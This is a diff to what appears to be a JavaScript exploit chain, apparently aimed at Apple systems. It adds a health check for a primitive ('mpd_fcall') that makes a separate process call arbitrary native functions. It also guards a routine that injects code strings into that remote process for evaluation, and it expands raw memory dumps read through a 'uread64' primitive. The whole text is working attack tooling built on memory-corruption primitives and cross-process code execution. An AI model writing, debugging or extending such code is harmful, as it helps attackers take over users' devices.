@@ -8067,11 +8067,43 @@
       return segs;
     }
     let CFSTRINGGETLENGTH = func_resolve("CFStringGetLength");
+    function mpd_fcall_health_check() {
+      let retval_ptr = surface_address + 0x428n; // final_fcall_buf_local + 0x28n
+      LOG(`[DIAG] fcall health check: retval_ptr=${retval_ptr.hex()} current_val=${uread64(retval_ptr).hex()}`);
+      // Dump fcall buffer state
+      let fcall_buf_0x400 = surface_address + 0x400n;
+      for (let off = 0n; off < 0x60n; off += 0x8n) {
+        let v = uread64(fcall_buf_0x400 + off);
+        if (v !== 0n) LOG(`[DIAG] fcall buf [+${off.hex()}]=${v.hex()}`);
+      }
+      // Try a simple fcall: calloc(1, 8) with short timeout
+      let test = mpd_fcall_internal(CALLOC, 1n, 8n, 0n, 0n, 0n, 0n, 0n, 0n, false, false, 5000n);
+      if (test === 0xDEADn) {
+        LOG("[DIAG] fcall health check FAILED — mpd_fcall(CALLOC) timed out after 5s");
+        // Try reinit
+        LOG("[DIAG] attempting fcall reinit...");
+        setup_nativefcall_fcall();
+        let test2 = mpd_fcall_internal(CALLOC, 1n, 8n, 0n, 0n, 0n, 0n, 0n, 0n, false, false, 5000n);
+        if (test2 === 0xDEADn) {
+          LOG("[DIAG] fcall reinit FAILED — still timing out");
+          return false;
+        }
+        LOG(`[DIAG] fcall reinit OK, calloc returned=${test2.hex()}`);
+        return true;
+      }
+      LOG(`[DIAG] fcall health check OK, calloc returned=${test.hex()}`);
+      return true;
+    }
     function eval_code_on_mpd(code_str, label, offset) {
       let te2 = new TextEncoder();
       let bytes = te2.encode(code_str);
       let byteLen = BigInt(bytes.length);
       let woff = 0;
+      // fcall health check before attempting CFStringCreateWithBytes
+      if (!mpd_fcall_health_check()) {
+        LOG(`[MPD] SEG-EVAL: fcall mechanism dead, cannot eval ${label}`);
+        return false;
+      }
       while (woff < bytes.length) {
         let sz = BigInt(Math.min(bytes.length - woff, Number(chunk_size)));
         for (let i = 0; i < Number(sz); i++) fast_scratchpad_u8[i] = bytes[woff + i];
@@ -8082,7 +8114,7 @@
       let remote = surface_address_remote + offset;
       let cfstr = mpd_fcall(CFSTRINGCREATEWITHBYTES, kCFAllocatorDefault, remote, byteLen, kCFStringEncodingUTF8, 0n);
       let lenCheck = mpd_fcall(CFSTRINGGETLENGTH, cfstr);
-      LOG(`[MPD] SEG-EVAL: ${label} ${bytes.length}B CFStrLen=${lenCheck}`);
+      LOG(`[MPD] SEG-EVAL: ${label} ${bytes.length}B cfstr=${cfstr.hex()} CFStrLen=${lenCheck}`);
       if (lenCheck === 0xdeadn || lenCheck === 0n) {
         LOG(`[MPD] SEG-EVAL: CFString FAILED for ${label}, skipping`);
         return false;
@@ -8149,7 +8181,7 @@
       let elapsed = Date.now() - poll_start;
       // Log every 10s or when marker changes
       if (elapsed - (last_log_time - poll_start) > 5000 || pm0 !== pe_marker0) {
-        LOG(`[MPD] pe_main poll ${elapsed}ms: [0x3F00]=${pm0.hex()} [0x3F08]=${pm1.hex()} [0x3F10]=${uread64(surface_address + 0x3F10n).hex()} [0x3F18]=${uread64(surface_address + 0x3F18n).hex()} [0x3F20]=${uread64(surface_address + 0x3F20n).hex()} d2=${uread64(surface_address + 0x3F48n).hex()}`);
+        LOG(`[MPD] pe_main poll ${elapsed}ms: [0x3F00]=${pm0.hex()} [0x3F08]=${pm1.hex()} [0x3F10]=${uread64(surface_address + 0x3F10n).hex()} [0x3F18]=${uread64(surface_address + 0x3F18n).hex()} [0x3F20]=${uread64(surface_address + 0x3F20n).hex()} [0x3F28]=${uread64(surface_address + 0x3F28n).hex()} [0x3F30]=${uread64(surface_address + 0x3F30n).hex()} [0x3F38]=${uread64(surface_address + 0x3F38n).hex()} [0x3F40]=${uread64(surface_address + 0x3F40n).hex()} [0x3F48]=${uread64(surface_address + 0x3F48n).hex()} [0x3F50]=${uread64(surface_address + 0x3F50n).hex()} [0x3F58]=${uread64(surface_address + 0x3F58n).hex()} [0x3F5C]=${uread64(surface_address + 0x3F5Cn).hex()} [0x3F60]=${uread64(surface_address + 0x3F60n).hex()}`);
         pe_marker0 = pm0;
         pe_marker1 = pm1;
         last_log_time = Date.now();
